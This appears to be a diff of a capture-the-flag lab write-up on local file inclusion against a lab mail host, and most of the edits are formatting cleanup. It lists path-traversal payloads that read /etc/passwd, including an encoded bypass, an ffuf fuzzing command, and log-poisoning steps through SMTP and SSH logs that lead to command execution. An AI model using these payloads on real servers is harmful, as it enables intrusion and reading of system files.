@@ -15,7 +15,7 @@ Upgrade-Insecure-Requests: 1
 Priority: u=0, i
 ```
 
-As found previously, the `profile.png` is present in the `/uploads` directory. Thus, it appears that the `img` query input will be used to search for a file in that directory.&#x20;
+As found previously, the `profile.png` is present in the `/uploads` directory. Thus, it appears that the `img` query input will be used to search for a file in that directory.
 
 Possible path: `/var/www/html/uploads/profile.png`.
 
@@ -25,19 +25,17 @@ With knowledge of the current directory, I started off with simple payloads:
 
 1. Path traversal
    * `../../../../etc/passwd`
-   * `%2E%2E%2F%2E%2E%2F%2E%2E%2F%2E%2E%2Fetc%2Fpasswd`  (URL encoded)
+   * `%2E%2E%2F%2E%2E%2F%2E%2E%2F%2E%2E%2Fetc%2Fpasswd` (URL encoded)
    * `..//..//..//..//etc/passwd`
    * `%2E%2E%2F%2F%2E%2E%2F%2F%2E%2E%2F%2F%2E%2E%2F%2Fetc%2Fpasswd` (URL encoded)
 2. Remote public resource
    * [https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcTAx6camOf\_G96Zcs2Zj34Yjmy0ysPd-p0oJQ\&s](https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcTAx6camOf_G96Zcs2Zj34Yjmy0ysPd-p0oJQ\&s)
 
-
-
 ### Brute force discovery
 
 I performed a brute force attack using `ffuf`, with the [wordlist](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/Intruders/JHADDIX_LFI.txt):
 
-* Cookie: `-H "Cookie: PHPSESSID=xxxx"`&#x20;
+* Cookie: `-H "Cookie: PHPSESSID=xxxx"`
 * Filter out empty responses: `--fs 0`
 
 {% code overflow="wrap" %}
@@ -48,7 +46,7 @@ $ ffuf -w /<wordlist> -u http://<target>:50000/profile.php?img=FUZZ -H "Cookie: 
 
 The payload: `....//....//....//....//....//....//....//....//....//etc/passwd` was found to work:
 
-<figure><img src="../../../../.gitbook/assets/image (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../.gitbook/assets/image (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 This provides us the following information:
 
@@ -78,7 +76,7 @@ I tried accessing the following log files (appended to found payload above):
 /usr/local/apache2/log/error_log
 ```
 
-#### 1. SMTP (port 25)  \~ `/var/log/syslog`
+#### 1. SMTP (port 25) \~ `/var/log/syslog`
 
 From enumeration of the _**SMTP**_ commands, I found a few that will directly log user inputs into the log file:
 
@@ -106,7 +104,7 @@ The following command allows us to read the last 20 lines of the log file. Remem
 
 We can now replace the command to look around the directory and view the contents of the text file to retrieve our final flag!
 
-#### 2. SSH (port 22) \~ `/var/log/auth.log`&#x20;
+#### 2. SSH (port 22) \~ `/var/log/auth.log`
 
 **Username**
 
@@ -134,6 +132,6 @@ This method works.
 
 With the `img` payload value of `#` (`/profile.php?img=#`), we are presented with a status **400** response:
 
-<figure><img src="../../../../.gitbook/assets/image (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../../.gitbook/assets/image (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Even though this does not allow for any direct exploits, it tells us the hostname: `mail.filepath.lab.`
